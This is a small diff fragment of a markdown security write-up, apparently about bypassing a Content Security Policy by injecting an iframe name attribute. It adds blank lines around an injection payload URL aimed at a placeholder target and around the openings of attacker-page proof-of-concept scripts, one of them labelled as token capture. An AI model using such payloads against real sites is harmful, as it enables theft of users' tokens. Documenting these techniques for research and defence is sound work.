@@ -38,11 +38,13 @@ x.contentWindow[0].location = 'about:blank';
 ### Example
 
 **Injection payload:**
+
 ```
 https://target.example.com/page?param=%22><iframe name=%27
 ```
 
 **Attacker page PoC:**
+
 ```html
 <script>
 function cspBypass(win) {
@@ -56,6 +58,7 @@ function cspBypass(win) {
 ```
 
 **Alternate — named token capture:**
+
 ```html
 <script>
 function cspBypass(win) {
